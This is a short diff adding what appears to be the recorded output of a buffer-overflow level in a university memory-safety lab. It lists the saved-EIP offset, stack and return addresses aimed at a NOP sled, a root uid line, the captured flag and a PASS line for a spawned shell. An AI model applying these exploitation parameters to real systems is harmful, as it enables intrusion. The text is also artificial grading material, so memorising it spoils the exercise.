@@ -1,0 +1,10 @@
+buf @ 0xffffd318
+uid=0(root) gid=0(root) groups=0(root)
+flag{cs161-memory-safety-pwned}
+SHELL_SPAWNED_OK
+[*] saved-EIP offset = 212 bytes
+[*] buffer @ 0xffffd318 (ASLR disabled -> stable)
+[*] return -> 0xffffd3f0 (NOP sled -> shellcode above esp)
+
+[PASS] Level 3: injected shellcode spawned a real /bin/sh
+exit_status=0
